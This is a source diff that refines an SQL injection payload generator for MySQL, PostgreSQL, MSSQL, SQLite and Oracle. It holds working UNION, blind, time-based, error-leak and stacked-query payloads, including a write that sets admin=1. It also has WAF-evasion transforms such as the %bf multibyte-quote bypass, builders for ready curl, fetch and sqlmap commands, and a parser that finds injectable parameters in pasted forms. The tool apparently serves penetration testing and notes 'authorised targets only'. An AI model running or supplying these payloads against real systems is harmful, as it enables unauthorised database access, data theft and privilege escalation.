@@ -47,14 +47,28 @@ interface DbmsInfo {
   version: string;
   /** Substring(str, pos, len) in this dialect. */
   substr: (s: string, pos: number, len: number) => string;
-  /** Sleep for `n` seconds (used by time-blind). */
+  /** Sleep for `n` seconds (cheatsheet form). */
   sleep: (n: number) => string;
-  /** Does `expr` evaluate to true cause the sleep? Build an IF/CASE around the sleep. */
+  /** Sleep only when `cond` is true (cheatsheet form). */
   timeIf: (cond: string, n: number) => string;
+  /**
+   * The same two as what follows the closing quote of an injected string: a WHERE condition
+   * where the engine has a sleep usable in an expression, a second statement otherwise.
+   */
+  sleepTail: (n: number) => string;
+  timeIfTail: (cond: string, n: number) => string;
   /** List databases / schemas. */
   listDbs: string;
   /** List tables of the current database. */
   listTables: string;
+  /** One table name of the current database, as a scalar sub-select body. */
+  firstTable: string;
+  /** What a SELECT without a table needs (Oracle). */
+  dummyFrom: string;
+  /** UNION columns must have matching types: a text leak only fits a text column. */
+  strictUnion: boolean;
+  /** A plausible first character of the version string, for the guess payloads. */
+  versionStart: string;
   /** List columns of table T (as a literal 'T'). */
   listColumns: (table: string) => string;
   /** Error-based leak of `sub` (a scalar sub-select) into an error message, or null if n/a. */
@@ -73,10 +87,17 @@ const DB: Record<Dbms, DbmsInfo> = {
     substr: (s, p, l) => `SUBSTRING(${s},${p},${l})`,
     sleep: (n) => `SLEEP(${n})`,
     timeIf: (c, n) => `IF(${c},SLEEP(${n}),0)`,
+    sleepTail: (n) => `AND SLEEP(${n})`,
+    timeIfTail: (c, n) => `AND IF(${c},SLEEP(${n}),0)`,
     listDbs: 'SELECT schema_name FROM information_schema.schemata',
     listTables: 'SELECT table_name FROM information_schema.tables WHERE table_schema=database()',
+    firstTable:
+      'SELECT table_name FROM information_schema.tables WHERE table_schema=database() LIMIT 1',
+    dummyFrom: '',
+    strictUnion: false,
+    versionStart: '8',
     listColumns: (t) =>
-      `SELECT column_name FROM information_schema.columns WHERE table_name='${t}'`,
+      `SELECT column_name FROM information_schema.columns WHERE table_schema=database() AND table_name='${t}'`,
     errorLeak: (s) => `AND extractvalue(1,concat(0x7e,(${s})))`,
     unionVersionCol: '@@version',
     stacked: 'no',
@@ -86,8 +107,16 @@ const DB: Record<Dbms, DbmsInfo> = {
     substr: (s, p, l) => `SUBSTR(${s},${p},${l})`,
     sleep: (n) => `pg_sleep(${n})`,
     timeIf: (c, n) => `CASE WHEN ${c} THEN pg_sleep(${n}) ELSE pg_sleep(0) END`,
+    // pg_sleep() returns void, which is not a condition: select a constant from it instead.
+    sleepTail: (n) => `AND 1=(SELECT 1 FROM pg_sleep(${n}))`,
+    timeIfTail: (c, n) => `AND 1=(SELECT 1 FROM pg_sleep(CASE WHEN ${c} THEN ${n} ELSE 0 END))`,
     listDbs: 'SELECT datname FROM pg_database',
     listTables: "SELECT table_name FROM information_schema.tables WHERE table_schema='public'",
+    firstTable:
+      "SELECT table_name FROM information_schema.tables WHERE table_schema='public' LIMIT 1",
+    dummyFrom: '',
+    strictUnion: true,
+    versionStart: 'P',
     listColumns: (t) =>
       `SELECT column_name FROM information_schema.columns WHERE table_name='${t}'`,
     errorLeak: (s) => `AND 1=CAST((${s}) AS int)`,
@@ -99,8 +128,15 @@ const DB: Record<Dbms, DbmsInfo> = {
     substr: (s, p, l) => `SUBSTRING(${s},${p},${l})`,
     sleep: (n) => `WAITFOR DELAY '0:0:${n}'`,
     timeIf: (c, n) => `IF(${c}) WAITFOR DELAY '0:0:${n}'`,
+    // WAITFOR is a statement, never part of an expression: it runs as a second statement.
+    sleepTail: (n) => `; WAITFOR DELAY '0:0:${n}'`,
+    timeIfTail: (c, n) => `; IF(${c}) WAITFOR DELAY '0:0:${n}'`,
     listDbs: 'SELECT name FROM master..sysdatabases',
     listTables: "SELECT name FROM sysobjects WHERE xtype='U'",
+    firstTable: "SELECT TOP 1 name FROM sysobjects WHERE xtype='U'",
+    dummyFrom: '',
+    strictUnion: true,
+    versionStart: 'M',
     listColumns: (t) => `SELECT name FROM syscolumns WHERE id=object_id('${t}')`,
     errorLeak: (s) => `AND 1=CONVERT(int,(${s}))`,
     unionVersionCol: '@@version',
@@ -110,10 +146,15 @@ const DB: Record<Dbms, DbmsInfo> = {
     version: 'sqlite_version()',
     substr: (s, p, l) => `SUBSTR(${s},${p},${l})`,
     sleep: () => `randomblob(1000000000)`,
-    timeIf: (c, n) =>
-      `CASE WHEN ${c} THEN ${'randomblob(1000000000)'.repeat(1)} ELSE 0 END /* ${n}s via heavy op */`,
+    timeIf: (c) => `CASE WHEN ${c} THEN randomblob(1000000000) ELSE 0 END`,
+    sleepTail: () => `AND randomblob(1000000000)`,
+    timeIfTail: (c) => `AND CASE WHEN ${c} THEN randomblob(1000000000) ELSE 0 END`,
     listDbs: "SELECT 'main' /* SQLite: one database file */",
     listTables: "SELECT name FROM sqlite_master WHERE type='table'",
+    firstTable: "SELECT name FROM sqlite_master WHERE type='table' LIMIT 1",
+    dummyFrom: '',
+    strictUnion: false,
+    versionStart: '3',
     listColumns: (t) => `SELECT sql FROM sqlite_master WHERE type='table' AND name='${t}'`,
     errorLeak: null,
     unionVersionCol: 'sqlite_version()',
@@ -125,10 +166,23 @@ const DB: Record<Dbms, DbmsInfo> = {
     substr: (s, p, l) => `SUBSTR(${s},${p},${l})`,
     sleep: (n) => `dbms_pipe.receive_message(('a'),${n})`,
     timeIf: (c, n) => `CASE WHEN ${c} THEN dbms_pipe.receive_message(('a'),${n}) ELSE 0 END`,
+    // receive_message returns a number (1 on timeout), so it has to be compared.
+    sleepTail: (n) => `AND 1=dbms_pipe.receive_message(('a'),${n})`,
+    timeIfTail: (c, n) =>
+      `AND 1=(CASE WHEN ${c} THEN dbms_pipe.receive_message(('a'),${n}) ELSE 0 END)`,
     listDbs: 'SELECT DISTINCT owner FROM all_tables',
     listTables: 'SELECT table_name FROM all_tables',
-    listColumns: (t) => `SELECT column_name FROM all_tab_columns WHERE table_name='${t}'`,
-    errorLeak: (s) => `AND 1=(SELECT UPPER(XMLType(chr(60)||chr(58)||(${s})||chr(62))) FROM dual)`,
+    // user_tables: the first row of all_tables is a system table.
+    firstTable: 'SELECT table_name FROM user_tables WHERE rownum=1',
+    dummyFrom: ' FROM dual',
+    strictUnion: true,
+    versionStart: 'O',
+    // Unquoted identifiers are stored in upper case.
+    listColumns: (t) =>
+      `SELECT column_name FROM all_tab_columns WHERE table_name='${t.toUpperCase()}'`,
+    // The leaked name stops at the first character XML refuses in a name: hide the spaces.
+    errorLeak: (s) =>
+      `AND 1=(SELECT UPPER(XMLType(chr(60)||chr(58)||REPLACE((${s}),' ','_')||chr(62))) FROM dual)`,
     unionVersionCol: '(SELECT banner FROM v$version WHERE rownum=1)',
     stacked: 'no',
     sleepNote:
@@ -152,6 +206,8 @@ const nulls = (n: number, replaceAt?: { index: number; with: string }): string =
 export function buildPayloads(tech: Technique, dbms: Dbms, columns = 3): Payload[] {
   const db = DB[dbms];
   const out: Payload[] = [];
+  // An AND payload shows nothing (no row, no delay) unless the value before the quote matches a row.
+  const REAL = '(replace 1 with a value that exists)';
   const C = ' COMMENT'; // placeholder for the trailing line comment, substituted by applyWaf
 
   switch (tech) {
@@ -167,42 +223,47 @@ export function buildPayloads(tech: Technique, dbms: Dbms, columns = 3): Payload
     }
     case 'union': {
       const n = Math.max(1, columns);
+      const from = db.dummyFrom;
       out.push(
         { label: `Column count probe (${n})`, value: `' ORDER BY ${n}${C}` },
-        { label: `UNION with ${n} NULLs`, value: `' UNION SELECT ${nulls(n)}${C}` },
-        {
-          label: 'UNION leaking the version',
-          value: `' UNION SELECT ${nulls(n, { index: 0, with: db.unionVersionCol })}${C}`,
-        },
-        {
-          label: 'UNION leaking current tables',
-          value: `' UNION SELECT ${nulls(n, { index: 0, with: `(${db.listTables} LIMIT 1)` })}${C}`,
-        },
+        { label: `UNION with ${n} NULLs`, value: `' UNION SELECT ${nulls(n)}${from}${C}` },
       );
-      if (dbms === 'oracle') {
-        out.push({
-          label: 'Oracle: NULLs need FROM dual',
-          value: `' UNION SELECT ${nulls(n, { index: 0, with: db.unionVersionCol })} FROM dual${C}`,
-        });
-      }
+      // Where types must match, only a text column can carry a leak: one payload per position.
+      const positions = db.strictUnion ? Array.from({ length: n }, (_, i) => i) : [0];
+      const leak = (what: string, expr: string) => {
+        for (const index of positions) {
+          out.push({
+            label: positions.length > 1 ? `${what} (column ${index + 1})` : what,
+            value: `' UNION SELECT ${nulls(n, { index, with: expr })}${from}${C}`,
+          });
+        }
+      };
+      leak('UNION leaking the version', db.unionVersionCol);
+      leak('UNION leaking a table name', `(${db.firstTable})`);
       break;
     }
     case 'boolean-blind': {
       const char = db.substr(`(SELECT ${db.version})`, 1, 1);
       out.push(
-        { label: 'TRUE condition', value: `' AND 1=1${C}` },
-        { label: 'FALSE condition', value: `' AND 1=2${C}` },
-        { label: 'First version char = guess', value: `' AND ${char}='5'${C}` },
+        { label: `TRUE condition ${REAL}`, value: `1' AND 1=1${C}` },
+        { label: `FALSE condition ${REAL}`, value: `1' AND 1=2${C}` },
+        {
+          label: `First version char = guess ${REAL}`,
+          value: `1' AND ${char}='${db.versionStart}'${C}`,
+        },
       );
       break;
     }
     case 'time-blind': {
       out.push(
-        { label: `Unconditional sleep`, value: `' AND ${db.sleep(5)}${C}` },
-        { label: `Conditional sleep (true → delay)`, value: `' AND ${db.timeIf('1=1', 5)}${C}` },
+        { label: `Unconditional sleep ${REAL}`, value: `1' ${db.sleepTail(5)}${C}` },
         {
-          label: 'Leak one bit by timing',
-          value: `' AND ${db.timeIf(`${db.substr(`(SELECT ${db.version})`, 1, 1)}='5'`, 5)}${C}`,
+          label: `Conditional sleep (true → delay) ${REAL}`,
+          value: `1' ${db.timeIfTail('1=1', 5)}${C}`,
+        },
+        {
+          label: `Leak one bit by timing ${REAL}`,
+          value: `1' ${db.timeIfTail(`${db.substr(`(SELECT ${db.version})`, 1, 1)}='${db.versionStart}'`, 5)}${C}`,
         },
       );
       break;
@@ -222,7 +283,7 @@ export function buildPayloads(tech: Technique, dbms: Dbms, columns = 3): Payload
         },
         {
           label: 'Leak the first table',
-          value: `' ${db.errorLeak(`${db.listTables} LIMIT 1`)}${C}`,
+          value: `' ${db.errorLeak(db.firstTable)}${C}`,
         },
       );
       break;
@@ -231,12 +292,12 @@ export function buildPayloads(tech: Technique, dbms: Dbms, columns = 3): Payload
       const note =
         db.stacked === 'yes'
           ? ''
-          : ` /* stacked queries: ${db.stacked === 'no' ? 'usually NOT supported here' : 'driver-dependent'} */`;
+          : ` (stacked queries: ${db.stacked === 'no' ? 'usually NOT supported here' : 'driver-dependent'})`;
       out.push(
-        { label: 'Second statement', value: `'; ${db.listTables}${C}${note}` },
+        { label: `Second statement${note}`, value: `'; ${db.listTables}${C}` },
         {
-          label: 'Write (authorised targets only)',
-          value: `'; UPDATE users SET admin=1${C}${note}`,
+          label: `Write (authorised targets only)${note}`,
+          value: `'; UPDATE users SET admin=1${C}`,
         },
       );
       break;
@@ -247,8 +308,8 @@ export function buildPayloads(tech: Technique, dbms: Dbms, columns = 3): Payload
 
 // --------------------------------------------------------------------------- WAF transforms
 
-const KEYWORDS =
-  /\b(SELECT|UNION|FROM|WHERE|AND|OR|ORDER|BY|NULL|SLEEP|CONVERT|CAST|CONCAT|SUBSTRING|SUBSTR|VERSION|UPDATE|DELETE|INSERT|TABLE|DATABASE)\b/gi;
+const LITERAL_OR_KEYWORD =
+  /='[^']*'|\b(SELECT|UNION|FROM|WHERE|AND|OR|ORDER|BY|NULL|SLEEP|CONVERT|CAST|CONCAT|SUBSTRING|SUBSTR|VERSION|UPDATE|DELETE|INSERT|TABLE|DATABASE)\b/gi;
 
 /** Deterministic alternating case (no RNG): "SELECT" -> "SeLeCt". */
 function altCase(s: string): string {
@@ -264,7 +325,8 @@ export function applyWaf(raw: string, waf: Waf): string {
   const SENTINEL = '';
   let s = raw.replace(/ COMMENT/g, SENTINEL);
   if (waf.randomCase) {
-    s = s.replace(KEYWORDS, (m) => altCase(m));
+    // A literal after "=" is data ('table', 'USERS'): changing its case changes the query.
+    s = s.replace(LITERAL_OR_KEYWORD, (m) => (m.startsWith('=') ? m : altCase(m)));
   }
   if (waf.comment === '/**/') {
     // space2comment: significant spaces in the body become inline comments.
@@ -276,11 +338,20 @@ export function applyWaf(raw: string, waf: Waf): string {
   return s.split(SENTINEL).join(waf.comment === '/**/' ? term : ` ${term}`);
 }
 
-/** URL-encode a payload for a query string / body, honouring the %bf multibyte-quote bypass. */
+/**
+ * Encode a payload for a query string or a form body, honouring the %bf multibyte-quote bypass.
+ * Without the URL-encode option, only what the transport itself would eat is encoded: a raw "#"
+ * starts the fragment, "&" the next parameter, "+" and "%" change meaning, and a trailing space
+ * (the one "-- " needs) is stripped from a URL.
+ */
 export function urlEncodePayload(payload: string, waf: Waf): string {
-  if (!waf.urlEncode && !waf.bfPrefix) return payload;
-  // Encode quotes explicitly (encodeURIComponent leaves ' untouched) so %bf can precede them.
-  let enc = encodeURIComponent(payload).replace(/'/g, '%27');
+  let enc: string;
+  if (waf.urlEncode || waf.bfPrefix) {
+    // Encode quotes explicitly (encodeURIComponent leaves ' untouched) so %bf can precede them.
+    enc = encodeURIComponent(payload).replace(/'/g, '%27');
+  } else {
+    enc = payload.replace(/[%&#+\s]/g, (c) => encodeURIComponent(c));
+  }
   if (waf.bfPrefix) {
     // Prepend %bf before the first quote: the GBK lead byte swallows a backslash the WAF may add.
     enc = enc.replace('%27', '%bf%27');
@@ -303,7 +374,19 @@ const PLACEHOLDER_URL = 'https://target.example/vuln.php';
 
 function fullUrl(t: Target, encoded: string): string {
   const base = t.baseParams ? `${t.baseParams}&` : '';
-  return `${t.url}?${base}${t.param}=${encoded}`;
+  const url = withoutParam(t.url, t.param);
+  const sep = !url.includes('?') ? '?' : /[?&]$/.test(url) ? '' : '&';
+  return `${url}${sep}${base}${t.param}=${encoded}`;
+}
+
+/** The URL as pasted, without its fragment and without the parameter about to be injected. */
+function withoutParam(url: string, param: string): string {
+  const [page = '', ...rest] = url.replace(/#.*$/s, '').split('?');
+  const kept = rest
+    .join('?')
+    .split('&')
+    .filter((p) => p !== '' && p.split('=')[0] !== param);
+  return kept.length ? `${page}?${kept.join('&')}` : page;
 }
 
 /** A browser-console fetch() snippet that sends the payload (run it against your own target). */
@@ -321,15 +404,14 @@ export function fetchSnippet(t: Target, payload: string, waf: Waf): string {
 /** A curl command that sends the payload. */
 export function curlCommand(t: Target, payload: string, waf: Waf): string {
   const url = t.url || PLACEHOLDER_URL;
-  const enc = urlEncodePayload(payload, waf);
-  if (t.method === 'GET') {
-    return `curl -s -G ${shq(url)} --data-urlencode ${shq(`${t.param}=${payload}`)}`;
-  }
-  const body = `${t.baseParams ? `${t.baseParams}&` : ''}${t.param}=${enc}`;
-  void body;
-  return `curl -s ${shq(url)} --data-urlencode ${shq(`${t.param}=${payload}`)}${
-    t.baseParams ? ` --data ${shq(t.baseParams)}` : ''
-  }`;
+  // --data-urlencode cannot carry the lone %bf byte: that payload goes in already encoded.
+  const data = waf.bfPrefix
+    ? `--data ${shq(`${t.param}=${urlEncodePayload(payload, waf)}`)}`
+    : `--data-urlencode ${shq(`${t.param}=${payload}`)}`;
+  const base = t.baseParams ? ` --data ${shq(t.baseParams)}` : '';
+  return t.method === 'GET'
+    ? `curl -s -G ${shq(withoutParam(url, t.param))}${base} ${data}`
+    : `curl -s ${shq(url)}${base} ${data}`;
 }
 
 /** The matching sqlmap command for the target + technique + WAF options. */
@@ -357,15 +439,14 @@ export function sqlmapCommand(t: Target, tech: Technique, dbms: Dbms, waf: Waf):
 }
 
 function sqlmapDbms(d: Dbms): string {
-  return (
-    {
-      mysql: 'MySQL',
-      postgresql: 'PostgreSQL',
-      mssql: 'Microsoft SQL Server',
-      sqlite: 'SQLite',
-      oracle: 'Oracle',
-    }[d] ?? d
-  );
+  // MSSQL: sqlmap's own alias, with no space for the shell to split on.
+  return {
+    mysql: 'MySQL',
+    postgresql: 'PostgreSQL',
+    mssql: 'MSSQL',
+    sqlite: 'SQLite',
+    oracle: 'Oracle',
+  }[d];
 }
 
 function sqlmapTampers(waf: Waf): string {
@@ -453,7 +534,7 @@ const DBMS_ERROR_SIGNS: { dbms: Dbms; re: RegExp }[] = [
     re: /microsoft sql server|odbc sql server|unclosed quotation mark|incorrect syntax near/i,
   },
   { dbms: 'oracle', re: /ORA-\d{5}|oracle error|quoted string not properly terminated/i },
-  { dbms: 'sqlite', re: /sqlite3?\.|sqlite error|unrecognized token|near ".*": syntax error/i },
+  { dbms: 'sqlite', re: /sqlite3?\.|sqlite[ _]error|unrecognized token|near ".*": syntax error/i },
 ];
 
 /** Infer the probable DBMS, method, parameter names and useful techniques from pasted text. */
@@ -468,11 +549,20 @@ export function guessContext(text: string): ContextGuess {
       break;
     }
   }
-  const method: Method = /method\s*=\s*["']?post/i.test(text) ? 'POST' : 'GET';
-  const params = [...text.matchAll(/name\s*=\s*["']([^"']+)["']/gi)].map((m) => m[1]!);
-  const url = text.match(/action\s*=\s*["']([^"']+)["']/i)?.[1] ?? '';
-  const q = url.match(/[?&]([^=]+)=/g);
-  if (q) for (const m of q) params.push(m.replace(/[?&=]/g, ''));
+  const method: Method = /method\s*=\s*["']?post|^\s*POST\s+\S/im.test(text) ? 'POST' : 'GET';
+  const params = [
+    ...text.matchAll(/<(?:input|select|textarea|button)\b[^>]*?\sname\s*=\s*["']?([^"'\s>]+)/gi),
+  ].map((m) => m[1]!);
+  // Query strings: a bare URL, a form action, the request line of a pasted request.
+  for (const [query] of text.matchAll(/\?[^\s"'<>#]+/g)) {
+    for (const m of query.replace(/&amp;/g, '&').matchAll(/[?&]([^=&?]+)=/g)) params.push(m[1]!);
+  }
+  // The urlencoded body of a pasted request: a line that is nothing but a=b&c=d.
+  if (method === 'POST') {
+    for (const [body] of text.matchAll(/^[\w.[\]%-]+=[^\s&<>]*(?:&[\w.[\]%-]+=[^\s&<>]*)*\s*$/gm)) {
+      for (const pair of body.split('&')) params.push(pair.split('=')[0]!);
+    }
+  }
   // Reasonable default techniques to try, most reliable first.
   const techniques: Technique[] = ['auth-bypass', 'union', 'boolean-blind', 'time-blind'];
   return { dbms, dbmsReason, method, params: [...new Set(params)], techniques };
